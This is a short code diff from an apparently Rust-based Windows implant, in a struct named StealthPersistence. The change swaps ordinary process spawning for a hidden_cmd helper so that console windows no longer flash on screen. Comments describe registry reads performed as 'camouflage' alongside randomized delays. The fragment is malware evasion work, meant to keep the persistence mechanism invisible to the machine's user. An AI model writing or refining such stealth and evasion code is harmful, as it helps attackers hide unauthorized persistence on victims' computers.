@@ -226,7 +226,8 @@ impl StealthPersistence {
         sleep(Duration::from_millis(rng.gen_range(1000..3000))).await;
         
         // Perform some innocent registry reads first (camouflage)
-        let _ = std::process::Command::new("reg")
+        // Uses hidden_cmd to prevent visible CMD window flash
+        let _ = crate::utils::hidden_cmd::hidden_cmd("reg")
             .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings"])
             .output();
         
@@ -277,7 +278,7 @@ impl StealthPersistence {
         }
         
         // More innocent registry queries
-        let _ = std::process::Command::new("reg")
+        let _ = crate::utils::hidden_cmd::hidden_cmd("reg")
             .args(&["query", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer"])
             .output();
         
